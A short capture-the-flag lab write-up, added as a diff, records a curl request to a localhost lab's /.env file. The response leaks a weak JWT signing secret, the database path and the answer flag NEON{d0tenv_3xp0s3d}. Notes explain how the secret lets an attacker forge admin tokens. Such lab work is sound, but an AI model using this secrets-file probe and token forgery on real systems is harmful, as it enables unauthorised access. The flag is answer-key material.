@@ -1,0 +1,20 @@
+# Command:
+#   curl -s -i http://127.0.0.1:8080/.env
+# Target: NULL//VOID lab (own, localhost-only)
+
+HTTP/1.1 200 OK
+X-Powered-By: Express
+Content-Type: application/octet-stream
+Content-Length: 832
+
+# Null & Void portal config (production!!)
+NODE_ENV=production
+JWT_SECRET=secret          <-- weak JWT signing key (HS256)
+JWT_ALG=HS256
+DB_FILE=./data/neon.db
+ADMIN_CONTACT=admin@nullvoid.local
+FLAG=NEON{d0tenv_3xp0s3d}   <-- FLAG #10
+
+# Impact: known JWT secret + alg => an attacker can forge a valid token
+# (e.g. admin claims) and bypass the /login gate on /admin, /dashboard, /profile.
+# DB_FILE points at ./data/neon.db (SQLite) - a target for any file-read primitive.
